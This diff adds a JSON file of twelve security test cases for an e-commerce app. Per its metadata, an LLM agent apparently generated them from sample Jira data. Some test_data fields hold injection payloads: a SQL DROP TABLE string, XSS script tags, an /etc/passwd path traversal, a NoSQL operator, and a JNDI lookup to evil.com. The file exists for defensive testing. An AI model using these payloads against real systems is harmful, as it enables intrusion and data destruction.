@@ -1,0 +1,513 @@
+{
+  "test_cases": [
+    {
+      "acceptance_criteria_id": "AC-001-3",
+      "automation_status": "automated",
+      "description": "Security test to verify password complexity requirements prevent weak passwords",
+      "estimated_execution_time": "3 minutes",
+      "expected_results": [
+        "Weak passwords are rejected",
+        "Password complexity rules are enforced",
+        "Error messages don't reveal password requirements to attackers",
+        "Password history prevents reuse",
+        "Brute force protection is active"
+      ],
+      "name": "Password Security Requirements Validation",
+      "preconditions": "User registration endpoint available, password policy configured",
+      "priority": "high",
+      "story_id": "STORY-001",
+      "tags": [
+        "security",
+        "password",
+        "validation"
+      ],
+      "test_data": {
+        "strong_passwords": [
+          "SecureP@ss123!",
+          "Compl3x!Pass#456"
+        ],
+        "weak_passwords": [
+          "123",
+          "password",
+          "abc",
+          "admin",
+          "qwerty"
+        ]
+      },
+      "test_id": "TC-SEC-001-3.1",
+      "test_steps": [
+        "Attempt registration with weak passwords",
+        "Verify rejection with appropriate error",
+        "Test password complexity rules",
+        "Check password history enforcement",
+        "Validate brute force protection"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-001-4",
+      "automation_status": "automated",
+      "description": "Security test for rate limiting and brute force attack prevention",
+      "estimated_execution_time": "5 minutes",
+      "expected_results": [
+        "Failed login attempts are tracked",
+        "Account lockout occurs after threshold",
+        "Rate limiting prevents automated attacks",
+        "Security logs capture attack attempts",
+        "Legitimate users can recover access"
+      ],
+      "name": "Authentication Brute Force Protection",
+      "preconditions": "Authentication service with rate limiting enabled",
+      "priority": "high",
+      "story_id": "STORY-001",
+      "tags": [
+        "security",
+        "rate-limiting",
+        "brute-force"
+      ],
+      "test_data": {
+        "attack_attempts": 10,
+        "lockout_duration": "15 minutes",
+        "max_attempts": 5,
+        "test_credentials": {
+          "email": "victim@test.com",
+          "password": "correct_password"
+        }
+      },
+      "test_id": "TC-SEC-001-4.1",
+      "test_steps": [
+        "Create legitimate user account",
+        "Attempt multiple failed logins",
+        "Verify rate limiting triggers",
+        "Check account lockout activation",
+        "Test legitimate login blocking",
+        "Validate security event logging"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-001-1",
+      "automation_status": "automated",
+      "description": "Security test for input validation and injection attack prevention",
+      "estimated_execution_time": "4 minutes",
+      "expected_results": [
+        "Malicious input is sanitized",
+        "SQL injection attempts fail",
+        "XSS payloads are neutralized",
+        "Special characters are handled safely",
+        "Error messages don't reveal system information"
+      ],
+      "name": "User Registration Input Validation Security",
+      "preconditions": "Registration endpoint with input validation",
+      "priority": "critical",
+      "story_id": "STORY-001",
+      "tags": [
+        "security",
+        "injection",
+        "xss"
+      ],
+      "test_data": {
+        "malicious_inputs": [
+          "'; DROP TABLE users; --",
+          "<script>alert('XSS')</script>",
+          "../../etc/passwd",
+          "${jndi:ldap://evil.com/a}"
+        ],
+        "safe_inputs": [
+          "normal@email.com",
+          "John Doe",
+          "Valid123!"
+        ]
+      },
+      "test_id": "TC-SEC-001-1.1",
+      "test_steps": [
+        "Submit malicious email formats",
+        "Test SQL injection in input fields",
+        "Attempt XSS payload injection",
+        "Check path traversal prevention",
+        "Validate error message security"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-001-2",
+      "automation_status": "automated",
+      "description": "Security test for email verification token protection",
+      "estimated_execution_time": "4 minutes",
+      "expected_results": [
+        "Verification tokens are cryptographically secure",
+        "Tokens have limited lifetime",
+        "Token reuse is prevented",
+        "Tokens are invalidated after use",
+        "Token brute force attacks fail"
+      ],
+      "name": "Email Verification Token Security",
+      "preconditions": "Email verification system active",
+      "priority": "high",
+      "story_id": "STORY-001",
+      "tags": [
+        "security",
+        "token",
+        "verification"
+      ],
+      "test_data": {
+        "token_length": 32,
+        "token_lifetime": "24 hours",
+        "test_email": "security@test.com"
+      },
+      "test_id": "TC-SEC-001-2.1",
+      "test_steps": [
+        "Generate verification token",
+        "Verify token randomness and length",
+        "Test token expiration",
+        "Attempt token reuse",
+        "Try token brute force attack"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-004-3",
+      "automation_status": "automated",
+      "description": "Security test for PCI compliance and payment data protection",
+      "estimated_execution_time": "6 minutes",
+      "expected_results": [
+        "Payment data is encrypted in transit",
+        "No payment data stored locally",
+        "PCI DSS compliance validated",
+        "SSL/TLS encryption enforced",
+        "Payment tokens are secure"
+      ],
+      "name": "Payment Processing Security and PCI Compliance",
+      "preconditions": "Payment processor configured, SSL certificates valid",
+      "priority": "critical",
+      "story_id": "STORY-004",
+      "tags": [
+        "security",
+        "pci",
+        "payment"
+      ],
+      "test_data": {
+        "test_card": {
+          "cvv": "123",
+          "expiry": "12/25",
+          "number": "4111111111111111"
+        },
+        "encryption_requirements": [
+          "TLS 1.2+",
+          "AES-256",
+          "RSA-2048"
+        ]
+      },
+      "test_id": "TC-SEC-004-3.1",
+      "test_steps": [
+        "Verify HTTPS enforcement",
+        "Check payment data encryption",
+        "Validate no local storage of card data",
+        "Test payment tokenization",
+        "Verify PCI compliance measures"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-002-5",
+      "automation_status": "automated",
+      "description": "Security test for search functionality against injection attacks",
+      "estimated_execution_time": "3 minutes",
+      "expected_results": [
+        "Search queries are sanitized",
+        "No unauthorized data access",
+        "SQL injection in search fails",
+        "NoSQL injection attempts blocked",
+        "Search rate limiting active"
+      ],
+      "name": "Product Search Security Validation",
+      "preconditions": "Product search service available",
+      "priority": "medium",
+      "story_id": "STORY-002",
+      "tags": [
+        "security",
+        "search",
+        "injection"
+      ],
+      "test_data": {
+        "malicious_queries": [
+          "'; SELECT * FROM users; --",
+          "{$ne: null}",
+          "/../../../etc/passwd",
+          "<script>alert('xss')</script>"
+        ],
+        "normal_queries": [
+          "laptop",
+          "phone",
+          "electronics"
+        ]
+      },
+      "test_id": "TC-SEC-002-5.1",
+      "test_steps": [
+        "Submit normal search queries",
+        "Attempt SQL injection via search",
+        "Test NoSQL injection payloads",
+        "Try XSS in search terms",
+        "Validate search rate limiting"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-003-2",
+      "automation_status": "automated",
+      "description": "Security test for session management and cart data protection",
+      "estimated_execution_time": "4 minutes",
+      "expected_results": [
+        "Session tokens are secure",
+        "Cart data is protected",
+        "Session hijacking prevented",
+        "CSRF protection active",
+        "Session timeout enforced"
+      ],
+      "name": "Shopping Cart Session Security",
+      "preconditions": "Shopping cart with session management",
+      "priority": "high",
+      "story_id": "STORY-003",
+      "tags": [
+        "security",
+        "session",
+        "csrf"
+      ],
+      "test_data": {
+        "session_timeout": "30 minutes",
+        "test_cart_data": [
+          {
+            "product_id": "PROD-001",
+            "quantity": 2
+          }
+        ]
+      },
+      "test_id": "TC-SEC-003-2.1",
+      "test_steps": [
+        "Analyze session token strength",
+        "Test session fixation attacks",
+        "Attempt CSRF attacks on cart",
+        "Verify session timeout behavior",
+        "Check cart data encryption"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-004-2",
+      "automation_status": "automated",
+      "description": "Security test for payment method selection and processing",
+      "estimated_execution_time": "5 minutes",
+      "expected_results": [
+        "Payment methods are validated",
+        "No payment data leakage",
+        "Secure payment redirects",
+        "Payment fraud detection active",
+        "Audit logs are complete"
+      ],
+      "name": "Payment Method Security Testing",
+      "preconditions": "Multiple payment methods configured",
+      "priority": "critical",
+      "story_id": "STORY-004",
+      "tags": [
+        "security",
+        "payment",
+        "fraud"
+      ],
+      "test_data": {
+        "payment_methods": [
+          "credit_card",
+          "paypal",
+          "apple_pay"
+        ],
+        "test_amounts": [
+          0.01,
+          9999999.99,
+          -100
+        ]
+      },
+      "test_id": "TC-SEC-004-2.1",
+      "test_steps": [
+        "Test payment method validation",
+        "Verify secure payment redirects",
+        "Check payment amount validation",
+        "Test fraud detection triggers",
+        "Validate payment audit logging"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-005-2",
+      "automation_status": "automated",
+      "description": "Security test for order tracking and information disclosure",
+      "estimated_execution_time": "3 minutes",
+      "expected_results": [
+        "Order access is authorized",
+        "No unauthorized order viewing",
+        "Tracking tokens are secure",
+        "Personal data is protected",
+        "Access logs are maintained"
+      ],
+      "name": "Order Tracking Security and Access Control",
+      "preconditions": "Order tracking system active",
+      "priority": "medium",
+      "story_id": "STORY-005",
+      "tags": [
+        "security",
+        "authorization",
+        "privacy"
+      ],
+      "test_data": {
+        "order_ids": [
+          "ORD-001",
+          "ORD-002"
+        ],
+        "unauthorized_user": "hacker@evil.com"
+      },
+      "test_id": "TC-SEC-005-2.1",
+      "test_steps": [
+        "Attempt unauthorized order access",
+        "Test order ID enumeration",
+        "Verify tracking token security",
+        "Check personal data protection",
+        "Validate access control logs"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-006-1",
+      "automation_status": "automated",
+      "description": "Security test for user behavior tracking and privacy protection",
+      "estimated_execution_time": "4 minutes",
+      "expected_results": [
+        "User data collection is transparent",
+        "Privacy preferences are respected",
+        "Data anonymization is applied",
+        "No unauthorized tracking",
+        "GDPR compliance maintained"
+      ],
+      "name": "User Behavior Tracking Privacy Security",
+      "preconditions": "Analytics and tracking systems active",
+      "priority": "high",
+      "story_id": "STORY-006",
+      "tags": [
+        "security",
+        "privacy",
+        "gdpr"
+      ],
+      "test_data": {
+        "privacy_settings": [
+          "opt_out",
+          "minimal",
+          "full"
+        ],
+        "tracking_events": [
+          "page_view",
+          "product_click",
+          "purchase"
+        ]
+      },
+      "test_id": "TC-SEC-006-1.1",
+      "test_steps": [
+        "Verify privacy policy compliance",
+        "Test opt-out functionality",
+        "Check data anonymization",
+        "Validate consent management",
+        "Test data retention policies"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-007-1",
+      "automation_status": "automated",
+      "description": "Security test for review submission and content validation",
+      "estimated_execution_time": "3 minutes",
+      "expected_results": [
+        "Review content is sanitized",
+        "Spam and abuse prevention active",
+        "No malicious content published",
+        "Review bombing protection",
+        "User authentication verified"
+      ],
+      "name": "Product Review Security and Content Protection",
+      "preconditions": "Review system with content moderation",
+      "priority": "medium",
+      "story_id": "STORY-007",
+      "tags": [
+        "security",
+        "content",
+        "spam"
+      ],
+      "test_data": {
+        "malicious_reviews": [
+          "<script>alert('xss')</script>",
+          "Visit evil.com for free money!",
+          "INSERT INTO reviews VALUES(...)"
+        ],
+        "spam_indicators": [
+          "repeated_content",
+          "excessive_links",
+          "fake_ratings"
+        ]
+      },
+      "test_id": "TC-SEC-007-1.1",
+      "test_steps": [
+        "Submit malicious review content",
+        "Test XSS in review text",
+        "Attempt review spam attacks",
+        "Verify content moderation",
+        "Check user authentication"
+      ],
+      "test_type": "security"
+    },
+    {
+      "acceptance_criteria_id": "AC-008-1",
+      "automation_status": "automated",
+      "description": "Security test for wishlist access control and data protection",
+      "estimated_execution_time": "3 minutes",
+      "expected_results": [
+        "Wishlist access is authorized",
+        "No unauthorized wishlist viewing",
+        "Wishlist data is protected",
+        "Sharing controls work properly",
+        "Privacy settings respected"
+      ],
+      "name": "Wishlist Security and Access Control",
+      "preconditions": "Wishlist feature with access controls",
+      "priority": "low",
+      "story_id": "STORY-008",
+      "tags": [
+        "security",
+        "access-control",
+        "privacy"
+      ],
+      "test_data": {
+        "wishlist_items": [
+          "PROD-001",
+          "PROD-002"
+        ],
+        "unauthorized_access": "attacker@evil.com"
+      },
+      "test_id": "TC-SEC-008-1.1",
+      "test_steps": [
+        "Attempt unauthorized wishlist access",
+        "Test wishlist enumeration",
+        "Verify sharing permissions",
+        "Check data protection measures",
+        "Validate privacy controls"
+      ],
+      "test_type": "security"
+    }
+  ],
+  "test_generation_metadata": {
+    "acceptance_criteria_coverage": "31%",
+    "generated_by": "MCP LLM Agent",
+    "generation_timestamp": "2025-09-03T00:00:00Z",
+    "source_data": "sample_jira_data.json",
+    "story_coverage": "100%",
+    "test_types_generated": [
+      "security"
+    ],
+    "total_test_cases": 12
+  },
+  "test_type": "security"
+}
